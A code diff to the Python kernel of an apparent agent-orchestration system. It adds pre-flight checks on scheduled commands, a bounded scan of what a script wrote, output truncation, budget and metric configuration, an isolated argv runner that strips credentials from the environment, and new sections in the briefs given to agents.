@@ -15,6 +15,8 @@ import os
 import pwd
 import re
 import shlex
+import shutil
+import sqlite3
 import subprocess
 import sys
 import tomllib
@@ -32,9 +34,10 @@ from holon.core import contract, vocab
 from holon.core.contract import EnvelopeError
 from holon.bylaws import units
 from holon.core.db import connect, migrate, now, write_txn, close as db_close
+from holon.core.ids import new_id
 from holon.core.paths import Home
 from holon.core.vocab import CHAIR, EXECUTIVE
-from holon.execution import autonomy, briefs, drivers, bylaws, grading, isolation, security
+from holon.execution import autonomy, briefs, drivers, bylaws, grading, isolation, security, failure
 from holon.execution.briefs import kernel_env
 from holon.execution import policy as run_policy
 from holon.execution.org import Org, approver_ref
@@ -43,31 +46,268 @@ from holon.execution.schedules import Schedules, unstaffed_stages, staffing_note
 from holon.execution import staleness
 from holon.execution.work import CHECKING, HELD, Claimant, Rules, TransitionError, Work
 
+# `0` is OFF for a maximum only where the metric is not a RATE and zero is not a meaningful
+# ceiling (the dollar bound, as in `[budget]`). The rate bounds keep their own convention: a
+# rate's own maximum (1.0) is unreachable and so is off by itself, and `rejection_rate_max = 0`
+# is the real bound "no rejections allowed" — not "no bound at all". See BYLAWS §6.
+METRIC_ZERO_IS_OFF = ("cost_per_verified_result_max",)
+
+# How much of a command's own output the work record keeps. A command's output IS its result, and
+# the old tail-only 8000 characters threw away the beginning (what the command was doing) and left
+# the rest only in a log file the collector deletes.
+SCRIPT_OUTPUT_CHARS = 262_144
+
+# How many filesystem entries a script's write measurement may read. The token-less lane must stay
+# cheap, so the scan is bounded and says so when it is skipped rather than reading forever.
+SCRIPT_WRITE_SCAN_MAX = 5_000
+
+# Programs that take a SCRIPT as their argument, so the script is an input the command cannot run
+# without and `_command_resolves` checks it beside the interpreter. A bare name only (the resolved
+# path's basename is compared), so a versioned or wrapped launcher is not silently excluded — the
+# gate is deliberately narrow because its failure mode is a disabled schedule.
+_INTERPRETERS = frozenset({"python", "python2", "python3", "sh", "bash", "zsh", "dash", "fish",
+                           "node", "deno", "bun", "ruby", "perl", "php", "lua", "Rscript"})
+
+
+def command_resolves(cmd: str) -> bool:
+    """Does this command resolve on this machine — its program, and its interpreter's script?
+
+    The command a schedule runs is a path the operator wrote when the operation was
+    approved, and it goes stale as the world moves. Measured live 2026-11-12: the
+    freelance-agency lanes named
+    `/home/ishanp/organism/organism/ventures/freelance-agency/scripts/inbox-scanner.py`,
+    which no longer exists — and the schedule kept firing it, failing with `can't open file
+    ... [Errno 2]` and exit 2, on a clock, forever. The lint reports the same path as an
+    error (`ref.command`) and the failure was live anyway.
+
+    So the command is checked BEFORE the work is instantiated: a command that is not
+    there is not run, and the schedule is turned off with the reason written on it. A
+    schedule that cannot do its work is a schedule that is over, and leaving it armed is
+    how a retired system keeps announcing itself.
+
+    THE FIRST TOKEN ALONE WAS NOT ENOUGH. `python3 /gone/script.py` resolved — the
+    interpreter is installed — and then failed at fire time with exactly the error this
+    gate exists to prevent, because the missing thing was an ARGUMENT. So an interpreter
+    (a known one, named bare) also has its script argument checked.
+
+    Deliberately narrow, because this gate DISABLES a schedule: only a `/`-bearing token
+    immediately after the interpreter is treated as the script. A flag's value is never
+    resolved (`--out /tmp/new.log` is a path the command may create, and disabling a
+    schedule for a file it has not written yet would be a false positive that stops work).
+    The residual is honest: `python3 -u /gone/x.py` is not caught, because the token after
+    the interpreter is `-u`. Precision over recall, in a gate whose failure mode is
+    cancelled work.
+
+    A module-level function, not a method, because the doctor runs it over every enabled
+    schedule as a pre-flight and has no Kernel method to borrow — and a check that skips
+    the gate it is meant to mirror is the defect this one was added to close.
+    """
+    parts = (cmd or "").split()
+    if not parts:
+        return False
+    if "/" in parts[0]:
+        if not Path(parts[0]).expanduser().exists():
+            return False
+    elif shutil.which(parts[0]) is None:
+        return False
+    if len(parts) > 1 and Path(parts[0]).name in _INTERPRETERS and "/" in parts[1]:
+        return Path(parts[1]).expanduser().exists()
+    return True
+SCRIPT_WRITE_SCAN_DEPTH = 4
+# The paths a command may name without leaving the department's reach: the system's own places.
+# The PRICE reads this list (naming /etc is not reaching outside -- every command names it), and
+# the WRITE SCAN reads it too (there is nothing to learn by walking /usr/bin). One list, two
+# readers: a path the price forgives and the scan hunts would be two rules about one thing.
+SCRIPT_IGNORED_PATHS = ("/", "/bin", "/usr", "/usr/bin", "/usr/local", "/usr/local/bin", "/etc",
+                        "/dev", "/dev/null", "/proc", "/sys", "/tmp", "/var", "/var/tmp")
+
+
+def _snapshot(roots: list[Path]) -> dict[str, tuple[int, int]]:
+    """What exists under `roots` now: path -> (mtime in ns, size).
+
+    Bounded on BOTH axes — entries and depth — because the token-less lane's whole promise is that
+    it is cheap, and a measurement that costs more than the command is not worth having. A
+    directory that cannot be read is skipped rather than guessed at, and the caller is told the
+    scan was capped so it can say the measurement is partial instead of claiming it is complete.
+    """
+    out: dict[str, tuple[int, int]] = {}
+    for root in roots:
+        try:
+            if root.is_file():
+                st = root.stat()
+                out[str(root)] = (st.st_mtime_ns, st.st_size)
+                continue
+            # The ROOT's own timestamp is recorded too: it is the only trace a file created and
+            # REMOVED inside it leaves, and the file diff cannot see a file that is gone.
+            try:
+                st = root.stat()
+                out[str(root)] = (st.st_mtime_ns, st.st_size)
+            except OSError:
+                pass
+            # Symlinked DIRECTORIES are followed. Measured 2026-11-13: `os.walk` does not descend
+            # into one by default, so a command that wrote through a link in its workdir wrote
+            # where nothing looked -- and a link is the cheapest way to step outside the area the
+            # scan covers. The cycle guard keeps a link that points at its own ancestor from
+            # walking forever; the entry cap keeps the cost bounded.
+            seen: set[str] = set()
+            for dirpath, dirnames, filenames in os.walk(root, followlinks=True):
+                try:
+                    real = os.path.realpath(dirpath)
+                except OSError:
+                    real = dirpath
+                if real in seen:
+                    dirnames[:] = []
+                    continue
+                seen.add(real)
+                depth = len(Path(dirpath).relative_to(root).parts)
+                if depth >= SCRIPT_WRITE_SCAN_DEPTH:
+                    dirnames[:] = []
+                for name in dirnames + filenames:
+                    if len(out) >= SCRIPT_WRITE_SCAN_MAX:
+                        return out
+                    try:
+                        # `stat`, not `lstat`: a write THROUGH a link changes the TARGET, and the
+                        # target's timestamp is what says so.
+                        st = (Path(dirpath) / name).stat()
+                    except OSError:
+                        continue
+                    out[str((Path(dirpath) / name))] = (st.st_mtime_ns, st.st_size)
+        except OSError:
+            continue
+    return out
+
+
+def _writes_between(before: dict[str, tuple[int, int]], after: dict[str, tuple[int, int]],
+                    roots: list[Path] | None = None) -> list[str]:
+    """The paths that appeared or changed: created files, and files the command touched.
+
+    A CREATE is the clear one. A TOUCH is reported too, because a command that rewrites a file in
+    place has written it whether the content changed or not — an approver who was told a command
+    only reads must not find it has been writing.
+    """
+    # A CONTAINER's mtime changes when a file is put inside it. The command did not write the
+    # directory; it wrote the file. The roots themselves are therefore not writes.
+    containers = {str(r) for r in (roots or [])}
+    out = []
+    for path, meta in after.items():
+        if path in containers:
+            continue
+        if path not in before:
+            out.append(path)
+        elif before[path] != meta:
+            out.append(path)
+    # A root whose own timestamp changed and where NO direct child was reported is a write that
+    # left no file: something was created and removed (or renamed) between the two snapshots, and
+    # the directory is the only trace it left. Measured 2026-11-13: a command that wrote a file
+    # and deleted it in the same second left NOTHING -- the file diff cannot see a file that is
+    # gone, and the root was excluded from the diff as a "container". The roots are excluded above
+    # because a container's timestamp changes when a file is put inside it (the file is the write,
+    # not the directory) -- but when no file is reported inside, the container's change IS the
+    # evidence, and it is reported as the directory that changed.
+    for root in containers:
+        b, a = before.get(root), after.get(root)
+        if b is None or a is None or b == a:
+            continue
+        if not any(os.path.dirname(p) == root.rstrip("/") for p in out):
+            out.append(root)
+    return sorted(out)
+
+
+def _keep_both_ends(text: str, limit: int) -> str:
+    """The head and the tail of `text`, with the elided middle named.
+
+    The tail carries a command's error; the head carries what it was doing. Dropping one of them
+    is how a result stops being evidence.
+    """
+    if len(text) <= limit:
+        return text
+    half = limit // 2
+    dropped = len(text) - limit
+    return f"{text[:half]}\n... [{dropped} characters elided] ...\n{text[-half:]}"
+
 DEFAULT_CONFIG = {
     "context": {"budget_chars": DEFAULT_BUDGET_CHARS, "recall_floor_chars": 3600, "unread_cap": 3},
     "planner": {"enforce_read_only": True, "trust_harness_read_only": False, "guard_ignore": []},
     "grading": {},
     "autonomy": {},
     "pipeline": {},
-    "memory": {"promotion_threshold": 2},
+    # M-5/M-7 knobs. `0` is OFF for the window, the file's one convention for an unset ceiling:
+    # the machinery ships, the number is the Chair's (docs/BYLAWS.md §6). `steering_slots` is the
+    # reachability budget and `novelty_slots` the exploration term inside it.
+    "memory": {"promotion_threshold": 2, "review_days": 0, "steering_slots": 25, "novelty_slots": 2},
     "healing": {"incident_dept": "it", "lease_expiries_for_incident": 2, "schedule_failures_for_incident": 3,
                 "run_failures_for_incident": 3, "doctor_every_min": 30, "backup_every_h": 24, "backup_to": "",
                 "build_regression_samples": 10, "build_regression_drop": 0.25},
-    "retention": {"runs_days": 0, "messages_days": 0, "backup_max_age_days": 7, "backup_keep": 3},
+    # M-4: memory's own logs. 0 = keep, like every other window here; the Chair names one.
+    "retention": {"runs_days": 0, "messages_days": 0, "episodes_days": 0, "recall_log_days": 0,
+                  "context_log_days": 0, "backup_max_age_days": 7, "backup_keep": 3},
     "pilot": {"depts": []},   # pilot departments: outside-reach floors at G4 — the Chair's call, job by job
     # G4 (the Chair-key-free external intake): [intake.dept.<slug>] names the grade floor and
     # the task classes a department's intake key may file. The key itself lives with the
     # scanner; only its hash is stored, and the key can never approve or decide.
     "intake": {"dept": {}},
+    # [dept.<slug>] -- what a department LARUNS, declared where the kernel can see it.
+    #
+    # A department's scripts were reachable only by knowing the path:
+    # `python3 departments/<slug>/scripts/<file>.py`. Measured 2026-11-16: 136 argparse
+    # CLIs across 14 locations, and nothing in the tree declared which of them a
+    # department owns or what one is for -- so `holon` could not list them, an agent
+    # had to guess a filename, and a script could be deleted (or added) with no record
+    # that the department's surface had changed.
+    #
+    # `entrypoints` names them; `undeclared` is the explicit, reasoned exception list,
+    # so a new script is a lint failure until someone either declares it or writes down
+    # why it is internal. Neither key is a grant: reach still comes from [scope].
+    "dept": {},
     # department secrets (G8, docs/BYLAWS.md §6): [secrets.dept.<slug>] VAR = path to a 0600 key file;
     # resolved into the run's environment at claim — the value never lives in config
     "secrets": {"dept": {}},
-    "cadence": {"dept_retro_days": 7, "dept_retro_min_proposals": 1, "probation_days": 14},
+    # `0` is OFF for a maximum only where the metric is not a rate and zero is not a meaningful
+    # ceiling. The rate bounds keep their own convention: a rate's own maximum (1.0) is
+    # unreachable and so is off by itself, and `rejection_rate_max = 0` is the real bound "no
+    # rejections allowed". See BYLAWS §6.
+    "cadence": {"dept_retro_days": 7, "dept_retro_min_proposals": 1, "probation_days": 14,
+                # A metric BREACH opens a department retro on its own, much shorter cadence than
+                # the weekly one — a department out of bounds is reviewed within the day, not in
+                # seven. It is rate-limited separately because a breach that persists would
+                # otherwise open a retro on every tick, and each retro is work with a body behind
+                # it: the loop would spend the very tokens the discipline exists to save.
+                "dept_retro_breach_days": 1},
     # a department rate past its bound (over min_samples) makes its retro due without proposals;
     # a _min of 0 or a _max of 1 turns that bound off
     "metrics": {"min_samples": 5, "verify_pass_rate_min": 0.5, "rework_rate_max": 0.5, "rejection_rate_max": 0.5,
-                "rubric_agreement_min": 0.8},
+                "rubric_agreement_min": 0.8,
+                # The token economy, bounded. `agent_share_max` is the share of a department's work
+                # in a body-waking lane. It is OFF by default (`_max = 1`), because the kernel does
+                # not know what a department is FOR: a department whose work is judgement work
+                # legitimately runs near 1.0, so the kernel has no opinion — this is an operator's
+                # dial. `cost_per_verified_result_max` is the same fact in money, and is also off by
+                # default (0 = no cap, as in [budget]): the kernel does not know the price of a body
+                # run on THIS instance's model, so it cannot pick a ceiling for the operator.
+                # `repeat_count_max` is how many times the department did its single most frequent
+                # body-waking kind of job — that repetition is the signal that the job is a command,
+                # not a judgement. Each names the metric that would show the quality cost, and the
+                # breach message prints it, so the reader sees the number and the cost together.
+                "agent_share_max": 1.0, "cost_per_verified_result_max": 0, "repeat_count_max": 30},
+    # TWO ceilings, because "how much work may this department do in a day" and "how many times
+    # may it try" are different questions and the answer to one is not the answer to the other.
+    #   max_runs_per_dept_per_day     -- every run STARTED in the last 24h counts. This is the
+    #                                    runaway bound: a department in a failure loop cannot
+    #                                    spin forever.
+    #   max_results_per_dept_per_day  -- only runs that PRODUCED A RESULT count. This is the
+    #                                    budget of work, and it is what the wakes were eating:
+    #                                    measured live 2026-11-12, `oss-growth` had 5 runs and
+    #                                    0 results in 24h (4 crashed, 1 timed out) while its
+    #                                    seven scheduled operations could not start, because
+    #                                    the failures had spent the allowance the operations
+    #                                    needed. A body that ran and REPORTED a failure did its
+    #                                    job; a body that died produced nothing and must not be
+    #                                    charged for work nobody received.
+    # 0 = no cap. Absent `max_results...` falls back to `max_runs...`, which is the old
+    # behaviour exactly.
     "budget": {"max_running_per_dept": 0, "max_runs_per_dept_per_day": 0,   # 0 = no cap
+               "max_results_per_dept_per_day": 0,
+               "results_cap_blocks": True,   # False: the results ceiling REPORTS, it does not stop work
                "tokens_per_run": 0, "cost_per_run": 0.0},   # H5: compiled into policy.json; 0 = no cap
     "notify": {"command": "", "dropped_marker": ""},   # e.g. a chat CLI with {message}; empty = no
                                                         # notifications. dropped_marker: the text the
@@ -78,11 +318,18 @@ DEFAULT_CONFIG = {
     "chair": {"channels": []},       # '<platform>:<user id>' refs whose channel messages are the Chair's (H8)
     # what employees may reach beyond their work's workdir; [scope.dept.<slug>] adds to it per department
     "scope": {"roots": [], "commands": [], "act_commands": []},
+    # the operator's FIRST-PARTY capability roots (docs/BYLAWS.md §14): the trees that hold the
+    # utilities this organization owns. lint scans them for an executable that no unit declares —
+    # an installed capability nobody declared is invisible to every body, which is how an agent
+    # comes to reinvent a tool that already exists. Empty = the check is off (the default, because
+    # a kernel cannot know which trees are first-party on a machine it has never seen)
+    "capability": {"roots": []},
     # machine checks the kernel runs in the workdir after every execute, before any verifier;
     # [checks.dept.<slug>] and [checks.class.<task_class>] add their own
     "checks": {"commands": [], "timeout_s": 600},
     # lanes (docs/BYLAWS.md §10): fast = one session for operation (G0) work; script = the kernel runs a command
-    "lanes": {"fast": True, "script_timeout_s": 600, "external_p_max": 0.5},
+    "lanes": {"fast": True, "script_timeout_s": 600, "external_p_max": 0.5,
+              "max_body_firings_per_day": 4},
     # a decision model for lane choice, rubric judging, failure triage and routing; empty url = off
     "classifier": dict(decisions.DEFAULTS),
     # the trust boundary (docs/BYLAWS.md §11): agents run as agent_user, through the runner, and reach the
@@ -113,6 +360,24 @@ OBJECTIVE_REVIEW = (
     "operations (`cron`, `lane`, `rubric`; an operation waits for its approver), or work to change an operation or its "
     "playbook. Retiring an operation is the Chair's (`holon schedule disable`): ask for it in an action. Set "
     "`objective_met` only when every key result is met by verified results.")
+def _metric_brief(m: dict) -> str:
+    """The metrics as a body reads them: the number, its sample size, and no number at all when
+    there is none.
+
+    `value: None` read as "nothing happened" is a different fact from "no sample yet", and a
+    sensor with no `n` is a number nobody can bound -- so the brief says which is which.
+    """
+    lines = []
+    for k, v in m.items():
+        if not isinstance(v, dict) or "value" not in v:
+            continue
+        val = v.get("value")
+        shown = "no sample yet" if val is None else (f"{val:.4g}" if isinstance(val, float) else str(val))
+        n = v.get("n")
+        lines.append(f"- {k}: {shown}" + (f" (n={n})" if n is not None else ""))
+    return "\n".join(lines) or "- no metrics recorded for this window"
+
+
 # what each lane costs and is for: the classifier's options, and the order "cheapest first" means
 LANE_OPTIONS = {
     "script": "deterministic: fixed inputs and fixed steps with no judgment; a shell or Python command does it "
@@ -123,6 +388,11 @@ LANE_OPTIONS = {
             "check",
 }
 assert tuple(LANE_OPTIONS) == vocab.LANES
+# How often a running SCRIPT command is asked whether its run is still the organization's. The body
+# path's default is 15 s (a harness's lease is an hour); a script's command is the kernel's own
+# child, a Chair's cancel is a person waiting for an answer, and a lease sweep must not find a
+# live command — so this lane asks every second.
+SCRIPT_ALIVE_EVERY_S = 1.0
 FAILURE_CAUSES = {
     "harness": "the agent harness crashed, hung, looped or misbehaved",
     "model": "the model endpoint errored, refused, rate-limited, timed out or returned garbage",
@@ -133,6 +403,11 @@ FAILURE_CAUSES = {
 CONFIG_KEYS = {s: set(v) for s, v in DEFAULT_CONFIG.items() if s not in ("grading", "autonomy", "pipeline")}
 CONFIG_KEYS["budget"] |= {"dept", "employee"}  # [budget.dept.<slug>], [budget.employee.<id>] overrides
 CONFIG_KEYS["scope"].add("dept")   # [scope.dept.<slug>] additions
+CONFIG_KEYS["checks"] |= {"dept", "class"}  # [checks.dept.<slug>], [checks.class.<task_class>]
+CONFIG_KEYS["smoke"].add("dept")  # [smoke.dept.<slug>]
+# [dept.<slug>] -- one level of nesting per department, not the [x.dept.<slug>] shape
+# the four sections above use: the section IS the department, so its keys are a flat set.
+CONFIG_KEYS["dept"] |= {"entrypoints", "undeclared"}
 CONFIG_KEYS["checks"] |= {"dept", "class"}  # [checks.dept.<slug>], [checks.class.<task_class>]
 CONFIG_KEYS["smoke"].add("dept")  # [smoke.dept.<slug>]
 CONFIG_KEYS["classes"] = set()   # [classes] org = [...], <dept slug> = [...]: checked by lint against departments
@@ -215,6 +490,14 @@ class KernelRules(Rules):
     def __init__(self, k: "Kernel"):
         self.k = k
 
+    def script_action_prices(self, work: dict, actions: list[dict],
+                             actor: str | None) -> dict[int, tuple[int, list[str], str | None]]:
+        return self.k._script_action_prices(work, actions, actor)
+
+    def price_script(self, spec: dict) -> tuple[int, list[str]]:
+        """The kernel prices a command; the graph asks. See `Kernel.price_script`."""
+        return self.k.price_script(**spec)
+
     def _pipeline(self, work: dict) -> dict:
         p = {**bylaws.PIPELINE_DEFAULTS, **self.k.config.get("pipeline", {})}
         if work.get("dept_id"):
@@ -282,6 +565,50 @@ class KernelRules(Rules):
         return None if g["floor"] == 0 else f"its grade floor is G{g['floor']} ({'; '.join(g['reasons'])})"
 
 
+def _smoke_payload(raw: str | None) -> tuple[str | None, list[dict]]:
+    """(timestamp, rows) from the smoke cache, tolerating any shape it could not parse.
+
+    **ONE READER, BECAUSE THERE WERE THREE AND THEY DISAGREED.** `smoke_results()`,
+    `smoke_blocked()` and `smoke_verdict_ts()` each opened this payload themselves, and each
+    had its own idea of what it could assume:
+
+      * `smoke_results()` read `cached["ts"]` by direct index -> a cache with no `ts` raised
+        `KeyError`, and because that read sits BEFORE the read-only branch it took that door
+        down too. Fixed in round 6 by switching to `.get()`, which closed the missing case and
+        left the wrong-TYPE case open: `ts and ts > "..."` on an int raises
+        `TypeError: '>' not supported between instances of 'int' and 'str'`.
+      * `smoke_blocked()` read `cached["results"]` and then `r.get("critical")` on each
+        element -- but iterating a dict yields its KEYS, so a `results` that is an object
+        raises `AttributeError: 'str' object has no attribute 'get'`. It runs on the path an
+        agent's claim takes.
+      * `smoke_verdict_ts()` had its own `try/except` that returned the timestamp whatever type
+        it was, so an int `ts` reached the doctor's message as "measured at 12345".
+
+    Measured 2026-11-16 through the real CLI: a cache with `{"ts": 12345, "results": []}` made
+    `holon --json doctor` -- both doors -- exit 1 with **0 bytes on stdout**, which is the
+    loudest failure this CLI has and the one the doctor exists to prevent.
+
+    So: the payload is parsed once, here, and every reader gets the same narrowed answer. A
+    timestamp that is not a string is absent; rows that are not objects are dropped. A cache the
+    kernel cannot read is a STALE cache, never a crash -- `_smoke_findings` labels whatever it
+    served, which is the honest answer and the whole point of dating the verdicts.
+    """
+    if not raw:
+        return None, []
+    try:
+        cached = json.loads(raw)
+    except (ValueError, TypeError):
+        return None, []
+    if not isinstance(cached, dict):
+        return None, []
+    ts = cached.get("ts")
+    rows = cached.get("results")
+    if not isinstance(rows, list):
+        return ts if isinstance(ts, str) else None, []
+    return (ts if isinstance(ts, str) else None,
+            [r for r in rows if isinstance(r, dict)])
+
+
 class Kernel:
     def __init__(self, home: Home, actor: str = CHAIR, readonly: bool = False):
         self.home = home
@@ -318,6 +645,13 @@ class Kernel:
         autonomy.policy(self.config)  # fail fast on a bad [autonomy] section
         self.work = Work(self.wconn, actor, KernelRules(self))
         self.memory = Memory(self.mconn)
+        # M-5/M-7: the memory budget and the review window are policy, so they are read here rather
+        # than defaulted inside the capability. `0` means OFF, the file's convention for a ceiling
+        # nobody has named; the slots carry real defaults because a budget of zero would be a
+        # different product rather than an unset one.
+        self.memory.review_window_days = int(self.config["memory"].get("review_days", 0) or 0)
+        self.memory.steering_slots = int(self.config["memory"].get("steering_slots", 25) or 0)
+        self.memory.novelty_slots = int(self.config["memory"].get("novelty_slots", 2) or 0)
         self.org = Org(self.wconn, actor, self.config, self.home)
         self.work.appliers["authority"] = lambda a: self.org.write_authority(
             a["approver"], a["task_class"], a["max_grade"], a["reason"])
@@ -372,13 +706,59 @@ class Kernel:
                 agent_user = named
         if not agent_user:
             return None
+        # The ADDRESS the runner serves is the one the root script recorded, when the config is
+        # silent -- the same rule as the account, and for the same reason: the unit reads this
+        # address AT START (one `holon-runner.service`, re-pointed rather than duplicated), so
+        # the address the kernel asks for and the address the runner serves are the same fact
+        # from one place. The config always wins.
+        runner = c["runner"]
+        if not runner:
+            try:
+                runner = (self.home.root / "isolation" / "runner-address").read_text().strip()
+            except OSError:
+                runner = ""
         return {"agent_user": agent_user, "broker": c["broker"] or f"@holon-broker-{iid}",
-                "runner": c["runner"] or f"@holon-runner-{iid}"}
+                "runner": runner or f"@holon-runner-{iid}"}
 
-    def _exec(self, cmd: str, cwd: str, env: dict, timeout_s: float) -> tuple[int, str]:
-        """A command the kernel runs for a work (a check, a script): as the agent user when isolated, since
-        it runs code an agent may have written. (exit code, output)."""
+    def exec_argv(self, argv: list[str], *, cwd: str, env: dict | None = None,
+                  timeout_s: float = 300.0) -> tuple[int, str]:
+        """Run an argv the kernel resolved itself, fenced the same way the script lane is.
+
+        WHY THIS EXISTS SEPARATELY FROM `_exec`
+        --------------------------------------
+        `_exec` takes a command STRING and hands it to `drivers.execute`, which is right for a
+        script-lane command an operator typed. A caller that already resolved a path to a real
+        file (a declared department entry point) must NOT re-render it into a shell string: the
+        path is data, and quoting it back into a command line is where an injection would live.
+
+        What it inherits from `_exec`, and why it matters:
+          * `_check_env()` -- the ALLOWLIST. Measured 2026-11-12: a script-lane command saw
+            HOLON_CHAIR_KEY_FILE, AWS_SECRET_ACCESS_KEY and a provider key, read the Chair key,
+            and a fragment landed IN THE WORK'S OUTPUT. `dept run` originally passed
+            `dict(os.environ)`, which reintroduced exactly that.
+          * `isolation.run` -- as the AGENT user when isolation is on. `dept run` originally
+            called `subprocess.run` directly, so an isolated agent reaching it through the
+            broker got a script running as the KERNEL user, defeating BYLAWS §11. It is actor
+            `employee` and therefore in `agent_commands()`: measured 2026-11-16, one of 76
+            commands an isolated agent may call.
+        """
+        import subprocess
+        environ = {**self._check_env(), **(env or {})}
         iso = self.isolation
+        if iso:
+            code, out, err = isolation.run(iso["runner"], argv, cwd, environ, timeout_s)
+            return code, out + err
+        try:
+            proc = subprocess.run(argv, cwd=cwd, env=environ, timeout=timeout_s,
+                                  capture_output=True, text=True)
+        except subprocess.TimeoutExpired:
+            return 124, "timed out"
+        return proc.returncode, (proc.stdout or "") + (proc.stderr or "")
+
+    def _exec(self, cmd: str, cwd: str, env: dict, timeout_s: float, alive=None,
+              alive_every_s: float | None = None) -> tuple[int, str]:
+        iso = self.isolation
+        poll = {"alive_every_s": alive_every_s} if alive_every_s is not None else {}
         if iso:
             # the same safe base the non-isolated branch gets: `_check_env` strips the Chair,
             # employee and run credentials and adds HOLON_HOME — and carries PATH, without which
@@ -386,9 +766,11 @@ class Kernel:
             # /usr/local/sbin:/usr/local/bin:/usr/bin, omitting ~/.local/bin where every granted
             # harness lives, so a bare `sourcehound` failed with 127 though the binary was
             # granted; the caller's env still overrides any name). The runner adds nothing.
-            code, out, err = isolation.run(iso["runner"], cmd, cwd, {**self._check_env(), **env}, timeout_s)
+            code, out, err = isolation.run(iso["runner"], cmd, cwd, {**self._check_env(), **env}, timeout_s,
+                                           alive=alive, **poll)
         else:
-            code, out, err = drivers.execute(cmd, cwd, {**self._check_env(), **env}, timeout_s)
+            code, out, err = drivers.execute(cmd, cwd, {**self._check_env(), **env}, timeout_s,
+                                             alive=alive, **poll)
         return code, out + err
 
     def _dept_scope(self, dept_id: str | None) -> str | None:
@@ -510,6 +892,62 @@ class Kernel:
                                    f"{tail.strip()[-400:]}\n```\n"
                                    "This defect was fixed and verified once; it is back. Find what regressed, "
                                    "fix it, and the guard passing again closes this.")
+                if r:
+                    out.append(r)
+        return out
+
+    def _invariant_triggers(self) -> list[dict]:
+        """U3 (bound invariants, 2026-11-14): a decision that names a [checks.class] runs on the
+        heartbeat like a guard. A guard is registered by an incident's fix; an invariant is registered
+        by the record that states it — so a lesson the organization wrote down is enforced from the
+        moment it is written, not from the next incident. This is the same loop as _guard_triggers
+        with a second source; a violation mints an incident whose title names the record, and the
+        guard stays registered until the record is retired."""
+        import re as _re
+        from holon.integrity.lint import DIST as _dist_path
+        out = []
+        d = _dist_path / "docs" / "decisions"
+        if not d.is_dir():
+            return out
+        for f in sorted(d.glob("AD-*.md")):
+            head = f.read_text(errors="replace")[:2000]
+            if not head.startswith("---"):
+                continue
+            fm = head.split("---", 2)[1]
+            def _key(name):
+                m = _re.search(rf"^{name}:\s*(.*)$", fm, _re.M)
+                return (m.group(1).strip().strip('"').strip("'") if m else "")
+            if _key("status") != "active":
+                continue
+            binding, subject = _key("binding"), _key("subject")
+            if not binding or binding.startswith("test:"):
+                continue          # a suite test is the release gate, not the heartbeat's
+            cmds = ((self.config.get("checks") or {}).get("class") or {}).get(binding, {}).get("commands", [])
+            if not cmds:
+                # A binding whose class is gone is a corpus defect, not a runtime incident: the doctor's
+                # ad.dead_binding reports it, and minting an incident per record per tick would make the
+                # incident stream the noise the binding exists to remove.
+                continue
+            code, tail = 0, ""
+            for cmd in cmds:
+                c, tt = self._exec(cmd, str(self.home.root), {}, 120)
+                code, tail = (code or c, tt or tail)
+            # The other half of the loop: an invariant that holds again closes the incident its
+            # violation opened, the same way the doctor's sweep closes a check that reads clean. Without
+            # this the incident waits for a body to investigate a cause that is already gone, and the
+            # queue fills with incidents nobody can fix.
+            if not code:
+                for t_ in self.wconn.execute(
+                        "SELECT id FROM tasks WHERE task_class='incident' AND status='open' AND title=?",
+                        (f"Incident: invariant {f.stem[:6]} violated",)).fetchall():
+                    self.work._finish(self.work.get(t_[0]), "done",
+                                      "the bound invariant holds again (the check reads clean)", actor="kernel")
+                continue
+            if code:
+                r = self._incident(f"Incident: invariant {f.stem[:6]} violated",
+                                   f"The decision {f.name} ({subject}) is violated: [checks.class.{binding}] "
+                                   f"exited {code} in {self.home.root}:\n```\n{tail.strip()[-400:]}\n```\n"
+                                   f"Restore the invariant, and the check passing again closes this.")
                 if r:
                     out.append(r)
         return out
@@ -639,6 +1077,13 @@ class Kernel:
                     f"- `{d['slug']}`: {d.get('mission') or d['name']}" for d in others)
                     + "\n\nWork another department should do is a child with its `dept` (in a decomposition) or "
                       "`$holon msg request <dept> …`; its head shapes it."))
+        if node["stage"] == "retro" and work.get("dept_id"):
+            # The review is TOLD to review the department's numbers, and an observe stage cannot run
+            # the command that prints them: the fence is 31 POSIX read tools with no `holon` in it.
+            # So the numbers travel with the brief -- the same fact the kernel already computed to
+            # decide the review was due. A retro that obeys its protocol is not refused for it.
+            extra.append(("The department's numbers (what this review is about)",
+                          _metric_brief(self.metrics(self._dept_slug(work["dept_id"])))))
         md, _ = compile_context(self.home, self.work, self.memory, node["id"],
                                 budget=int(self.config["context"]["budget_chars"]), run_id=run["id"],
                                 recall_floor=int(self.config["context"]["recall_floor_chars"]),
@@ -646,6 +1091,24 @@ class Kernel:
                                 employee=emp, predecessors=self.org.predecessors(emp["id"]) if emp else None,
                                 extra=extra)
         slug = self._dept_slug(node["dept_id"])
+        # WHAT THIS DEPARTMENT RUNS, in the brief.
+        #
+        # The defect [dept.<slug>] exists to fix is "an agent had to guess apply_job.py
+        # vs apply.py" -- and until this section existed nothing in the brief told it.
+        # The declaration was readable by `holon dept entrypoints` and by nothing an agent
+        # sees while working. Reach was already in the brief ("## Your reach"); surface was
+        # not. They are the two halves of a department.
+        entrypoints = [e for e in (self.dept_entrypoints(slug) if slug else []) if e["exists"]]
+        if entrypoints:
+            md += ("\n\n## What this department runs\n\n"
+                   "Declared entry points — invoke one with "
+                   f"`holon dept run {slug} <name>` rather than guessing a path:\n\n"
+                   + "\n".join(
+                       f"- `{e['name']}` — `holon dept run {slug} {e['name']}`"
+                       + (f" — {e['help']}" if e["help"] else "")
+                       + (f"\n  defaults: {' '.join(e['args'])}" if e.get("args") else "")
+                       for e in entrypoints)
+                   + "\n")
         if self.classes_for(slug) and node["stage"] in ("shape", "plan", "retro"):
             md += ("\n\n## Task classes\n\nNew or split work in " + (slug or "the organization") + " uses one of: "
                    + ", ".join(f"`{c}`" for c in self.classes_for(slug)) + ".\n")
@@ -662,10 +1125,41 @@ class Kernel:
         bdir = briefs.build(self.home, run, node, md, self.skills, slug, emp,
                             self.identity(emp["id"]) if emp else None, token, scope=scope,
                             policy=policy_doc, secrets=secrets_env)
+        # **WHAT THIS RUN HAD IN SCOPE, AS ROWS.** The auditor's first question is "which bricks
+        # were exercised today", and nothing could answer it: the ledger records that a stage ran,
+        # not which capabilities were on offer. The brief lists them, and reconstructing the answer
+        # from 2,231 briefs a day is not an answer. One insert per offered unit, in the same
+        # transaction as the run.
+        self._record_capabilities(run["id"], slug)
         if self.isolation:
             isolation.share_run_dir(bdir, self.isolation["agent_user"])
         self.work.set_run_paths(run["id"], str(bdir), str(bdir / "driver.log"))
